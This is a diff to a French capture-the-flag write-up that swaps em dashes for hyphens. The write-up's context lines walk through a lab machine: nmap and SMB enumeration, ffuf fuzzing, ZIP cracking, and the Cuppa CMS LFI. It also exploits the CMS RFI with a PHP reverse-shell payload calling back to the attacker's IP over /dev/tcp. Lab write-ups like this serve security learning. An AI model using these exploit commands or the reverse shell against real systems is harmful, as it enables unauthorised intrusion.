@@ -32,9 +32,9 @@ Scan Nmap  →  SSH (key-only) + Apache "My_RPG" + Samba (139/445)
 ## Techniques utilisées
 
 - Reconnaissance réseau (scan de ports/services)
-- Énumération SMB/Samba (`nxc`, `smbclient`) — partages anonyme & authentifié
+- Énumération SMB/Samba (`nxc`, `smbclient`) - partages anonyme & authentifié
 - Analyse du comportement Samba (`map to guest = Bad User` → faux positifs `(Guest)`)
-- Fuzzing web de répertoires (ffuf) — racine puis répertoire caché
+- Fuzzing web de répertoires (ffuf) - racine puis répertoire caché
 - Cassage d'archive ZIP protégée (`zip2john` + John, wordlist ciblée)
 - Génération de wordlist contextuelle (**CeWL**) + contournement anti-bot (User-Agent)
 - Exploitation **Cuppa CMS** : LFI puis RFI (`alertConfigField.php?urlConfig=`)
@@ -48,7 +48,7 @@ Scan Nmap  →  SSH (key-only) + Apache "My_RPG" + Samba (139/445)
 
 ---
 
-## 1. Reconnaissance — scan Nmap
+## 1. Reconnaissance - scan Nmap
 
 ```bash
 nmap -sC -sV -T4 10.10.0.5
@@ -63,7 +63,7 @@ PORT    STATE SERVICE     VERSION
 445/tcp open  netbios-ssn Samba smbd
 ```
 
-**Analyse :** trois surfaces — HTTP (Apache), **Samba** (139/445), et SSH. Point capital vérifié plus tard : le **SSH est en authentification par clé uniquement** (un `hydra ssh` renvoie *« does not support password authentication, method reply 4 »*). Un mot de passe seul ne suffira donc jamais pour SSH — il faudra un shell local ou une clé.
+**Analyse :** trois surfaces - HTTP (Apache), **Samba** (139/445), et SSH. Point capital vérifié plus tard : le **SSH est en authentification par clé uniquement** (un `hydra ssh` renvoie *« does not support password authentication, method reply 4 »*). Un mot de passe seul ne suffira donc jamais pour SSH - il faudra un shell local ou une clé.
 
 Un commentaire dans le code source de la page rappelle le thème et pointe vers Samba :
 
@@ -73,7 +73,7 @@ Un commentaire dans le code source de la page rappelle le thème et pointe vers 
 
 ---
 
-## 2. Énumération SMB — le partage anonyme et le compte `badeline`
+## 2. Énumération SMB - le partage anonyme et le compte `badeline`
 
 ```bash
 smbclient -L //10.10.0.5/ -N
@@ -109,7 +109,7 @@ La liste `passwords` n'est donc pas la clé directe du compte : c'est en réalit
 
 ---
 
-## 3. Fuzzing de la racine web — `/starrynight/` & `secrets.zip`
+## 3. Fuzzing de la racine web - `/starrynight/` & `secrets.zip`
 
 ```bash
 ffuf -w SecLists/Discovery/Web-Content/directory-list-2.3-medium.txt \
@@ -150,7 +150,7 @@ cat badeline_password.txt
 P4r7_0f_m3
 ```
 
-**Mot de passe de `badeline` obtenu :** `P4r7_0f_m3` (*« Part of me »* — Badeline est une partie de Madeline).
+**Mot de passe de `badeline` obtenu :** `P4r7_0f_m3` (*« Part of me »* - Badeline est une partie de Madeline).
 
 ---
 
@@ -213,11 +213,11 @@ ffuf -w SecLists/Discovery/Web-Content/directory-list-2.3-medium.txt \
 
 ---
 
-## 8. Cuppa CMS — LFI via `alertConfigField.php`
+## 8. Cuppa CMS - LFI via `alertConfigField.php`
 
 Cuppa CMS souffre d'une vulnérabilité connue d'inclusion de fichier (LFI **et** RFI) dans `alerts/alertConfigField.php`, via le paramètre `urlConfig` (aucune authentification requise).
 
-**LFI** — lecture de fichier local (le `../` remonte l'arborescence) :
+**LFI** - lecture de fichier local (le `../` remonte l'arborescence) :
 
 ```bash
 curl -s "http://10.10.0.5/theounderstars/admin/alerts/alertConfigField.php?urlConfig=../../../../../../../../etc/passwd"
@@ -233,11 +233,11 @@ badeline:x:1000:1000::/home/badeline:/bin/bash
 
 ---
 
-## 9. Cuppa CMS — RFI → RCE (reverse shell www-data)
+## 9. Cuppa CMS - RFI → RCE (reverse shell www-data)
 
 Le même paramètre `urlConfig` accepte une **URL distante** (`allow_url_include`) → on fait inclure un payload PHP hébergé sur la machine d'attaque (**Remote File Inclusion**).
 
-**Sur Kali** — payload + serveur HTTP (`10.8.0.237` = IP côté VPN) :
+**Sur Kali** - payload + serveur HTTP (`10.8.0.237` = IP côté VPN) :
 
 ```bash
 echo '<?php system("bash -c '"'"'bash -i >& /dev/tcp/10.8.0.237/4444 0>&1'"'"'"); ?>' > shell.php
@@ -285,7 +285,7 @@ EPI{********}
 
 🏁 **Challenge validé.**
 
-> À noter dans le home pour la suite (root.txt) : `.reminder.sh` (propriété **root**) et un dossier `share/` — pistes probables d'escalade de privilèges.
+> À noter dans le home pour la suite (root.txt) : `.reminder.sh` (propriété **root**) et un dossier `share/` - pistes probables d'escalade de privilèges.
 
 ---
 
